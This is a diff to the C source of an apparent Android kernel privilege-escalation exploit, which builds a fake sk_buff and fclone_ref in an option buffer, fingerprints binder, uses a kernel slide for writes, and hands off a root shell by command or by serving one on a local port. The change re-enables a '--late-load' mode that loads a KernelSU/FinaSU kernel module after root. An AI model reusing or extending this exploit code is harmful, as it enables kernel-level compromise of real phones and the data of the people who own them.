@@ -1781,6 +1781,8 @@ static int do_stage_b_write(uint64_t slide, uint64_t target, uint32_t delta,
     return 0;
 }
 
+#include "lateload.inc"
+
 /* Chain-buffer geometry check for the loaded profile: the fake sk_buff
  * and fclone_ref must fit inside the 448-byte option buffer, the binder
  * fingerprint fields inside the 96-byte peek, and the option allocation
@@ -2015,9 +2017,12 @@ static int run_preflight(int allowed_cpus, int old_cpu, int morph_cpu,
 static void usage(const char *program)
 {
     fprintf(stderr,
-            "usage: %s [--profile PATH] [--check | --cmd COMMAND | --serve [PORT]]\n"
+            "usage: %s [--profile PATH] [--late-load]\n"
+            "          [--check | --cmd COMMAND | --serve [PORT]]\n"
             "  --profile PATH   target kernel profile (default: %s)\n"
             "  --check          run non-destructive device preflight and exit\n"
+            "  --late-load      after root, load the installed KernelSU/FinaSU LKM\n"
+            "                   (does not clear __tracepoint_sys_exit.funcs)\n"
             "  --cmd COMMAND    after root, exec /system/bin/sh -c COMMAND\n"
             "  --serve [PORT]   after root, serve a root shell on 127.0.0.1\n"
             "                   (default port 14444)\n"
@@ -2040,6 +2045,7 @@ int main(int argc, char **argv)
     const char *command = NULL;
     bool serve = false;
     bool check_only = false;
+    bool late_load = false;
     int serve_port = 14444;
     char perr[256];
 
@@ -2054,10 +2060,7 @@ int main(int argc, char **argv)
         } else if (!strcmp(argv[i], "--check")) {
             check_only = true;
         } else if (!strcmp(argv[i], "--late-load")) {
-            fprintf(stderr,
-                    "[!] --late-load is disabled in this build: clearing "
-                    "__tracepoint_sys_exit.funcs needs an atomic 8-byte write, "
-                    "not two 32-bit subtracts; continuing with root-shell chain\n");
+            late_load = true;
         } else if (!strcmp(argv[i], "--profile")) {
             if ((int)i + 1 >= argc) {
                 usage(argv[0]);
@@ -2154,6 +2157,8 @@ int main(int argc, char **argv)
            q_cpu);
     if (check_only)
         return run_preflight(count, old_cpu, morph_cpu, v_cpu, q_cpu);
+    if (late_load && resolve_manager() != 0)
+        sb_log("[*] late-load manager resolution failed (continuing)\n");
     filter = build_hot_filter(HOT_X_DIVS);
     if (!filter) {
         fprintf(stderr, "[-] filter build failed\n");
@@ -2481,6 +2486,13 @@ int main(int argc, char **argv)
     /* A child shell must survive exec with uid 0 and full capabilities. */
     sb_log("[*] exec caps probe:\n");
     root_exec_probe();
+
+    if (late_load) {
+        if (late_load_attempt(slide, filter, cpus) == 0)
+            sb_log("LATE_LOAD_END live=1\n");
+        else
+            sb_log("LATE_LOAD_END live=0 (continuing with root shell)\n");
+    }
 
     root_handoff(command, serve, serve_port);
 }
